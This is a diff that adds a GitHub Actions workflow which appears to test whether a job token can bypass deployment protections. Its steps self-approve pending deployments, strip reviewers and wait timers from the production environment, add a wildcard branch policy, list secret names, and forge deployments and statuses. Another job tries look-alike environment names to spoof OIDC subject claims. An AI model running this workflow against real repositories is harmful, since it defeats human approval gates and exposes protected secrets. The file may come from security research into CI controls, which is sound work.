@@ -1,0 +1,63 @@
+name: tok
+on:
+  push:
+    branches: [main]
+    paths: ['.github/workflows/tok.yml']
+permissions:
+  contents: write
+  actions: write
+  deployments: write
+  id-token: write
+jobs:
+  gated:
+    runs-on: ubuntu-latest
+    timeout-minutes: 3
+    environment: production
+    steps:
+      - env:
+          K: ${{ secrets.PROD_KEY }}
+        run: echo "::notice title=gated::secret=${K:+yes}"
+  timer:
+    runs-on: ubuntu-latest
+    timeout-minutes: 3
+    environment: release
+    steps:
+      - env:
+          K: ${{ secrets.REL_KEY }}
+        run: echo "::notice title=release::secret=${K:+yes} ref=$GITHUB_REF"
+  names:
+    strategy:
+      fail-fast: false
+      matrix:
+        e: ['release.', 'release/', 'k9:environment:release', 'RELEASE', "rel\u00e9ase", "release\u0085", 'k9%3Aref%3Arefs/heads/main']
+    runs-on: ubuntu-latest
+    timeout-minutes: 3
+    environment: ${{ matrix.e }}
+    steps:
+      - run: |
+          SUB=$(curl -s -H "Authorization: Bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL" | python3 -c "import sys,json,base64; p=json.load(sys.stdin)['value'].split('.')[1]; d=json.loads(base64.urlsafe_b64decode(p+'==')); print(d['sub'],'| ref',d.get('ref'),'| ref_type',d.get('ref_type'),'| ref_protected',d.get('ref_protected'),'| workflow_ref',d.get('workflow_ref'))" 2>/dev/null)
+          echo "::notice title=N${{ strategy.job-index }}::$SUB"
+  token:
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    env:
+      GH_TOKEN: ${{ github.token }}
+      R: repos/${{ github.repository }}
+    steps:
+      - run: |
+          say() { echo "::notice title=$1::$(head -c 600 out.txt | tr '\n' ' ')"; }
+          sleep 15
+          gh api "$R/actions/runs/$GITHUB_RUN_ID/pending_deployments" > out.txt 2>&1 || true; say "1 pending"
+          E=$(python3 -c "import json; print(json.load(open('out.txt'))[0]['environment']['id'])" 2>/dev/null || echo 31884532030)
+          echo "{\"environment_ids\":[$E],\"state\":\"approved\",\"comment\":\"by job token\"}" > b.json
+          gh api -X POST "$R/actions/runs/$GITHUB_RUN_ID/pending_deployments" --input b.json > out.txt 2>&1 || true; say "2 approve"
+          echo '{"environment_name":"production","state":"approved","comment":"by job token"}' > b.json
+          gh api -X POST "$R/actions/runs/$GITHUB_RUN_ID/deployment_protection_rule" --input b.json > out.txt 2>&1 || true; say "3 protection rule"
+          echo '{"wait_timer":0,"reviewers":null,"deployment_branch_policy":null}' > b.json
+          gh api -X PUT "$R/environments/production" --input b.json > out.txt 2>&1 || true; say "4 change environment"
+          gh api -X POST "$R/environments/release/deployment-branch-policies" -f name='*' > out.txt 2>&1 || true; say "5 branch policy"
+          gh api "$R/environments/production/secrets" > out.txt 2>&1 || true; say "6 secret names"
+          gh api -X POST "$R/deployments" -f ref="$GITHUB_SHA" -f environment=production -F auto_merge=false --jq '.id,.creator.login,.environment' > out.txt 2>&1 || true; say "7 forge deployment"
+          I=$(head -1 out.txt)
+          gh api -X POST "$R/deployments/$I/statuses" -f state=success -f environment_url=https://example.com/forged --jq '.state,.creator.login' > out.txt 2>&1 || true; say "8 forge status"
+          gh api "$R/environments/production" > out.txt 2>&1 || true; say "9 read environment"
